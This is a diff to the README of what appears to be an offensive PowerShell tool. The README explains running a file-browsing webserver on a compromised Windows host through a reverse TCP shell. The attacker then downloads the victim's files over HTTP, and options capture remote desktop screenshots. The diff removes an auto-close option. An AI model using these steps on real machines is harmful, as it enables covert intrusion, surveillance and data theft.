@@ -57,7 +57,7 @@
 
    3º - Now remote execute webserver using the reverse tcp shell prompt (handler)<br />
 
-        [SKYNET] C:\Users\pedro\Desktop> powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -SClose 90
+        [SKYNET] C:\Users\pedro\Desktop> powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3
 
    4º - In attacker PC access **`'http://RHOST:8086/'`** (web browser) to read/browse/download files.<br />
 ![ijk](https://user-images.githubusercontent.com/23490060/98397228-ef5c1e00-2056-11eb-80b8-440fea0f8660.png)<br />
@@ -76,7 +76,6 @@
 |-STime|execute the python windows installer with **'xx'** delay time in between loops<br />The delay time its set in seconds and adds extra 4 seconds to the total time.<br />**eg:** -STime **16** (**16**+4=20) == Delay of 20 sec between each [<**-SForce**>] action|int|16|<br />
 |-SRec|Capture remote desktop screenshots before continue webserver execution.<br />The screenshots will be saved on **`$Env:TMP`** remote folder for later review.<br />**Capture 5 remote desktop screenshots:** .\webserver.ps1 -SRec 5|int|0|
 |-SRDelay|Capture remote desktop screenshots with **'xx'** seconds of delay between<br />each capture taken (screenshot capture loop function)|int|2|
-|-SClose|Force webserver to auto-close after **'xx'** seconds. If this value its set to **'0'**<br />Then the webserver will run until **`CTRL+C`** its pressed. This stops webserver<br />and exits reverse tcp shell connection. If [<**-SClose**>] parameter its used, then<br />webserver will auto-close after a specified number of seconds but our reverse tcp shell **stays open**, and we can execute the server again at any time needed.|int|90|
 
 ![ok](https://user-images.githubusercontent.com/23490060/98428268-a462fa80-2098-11eb-8708-3f67aa81cfd1.png)<br />
 
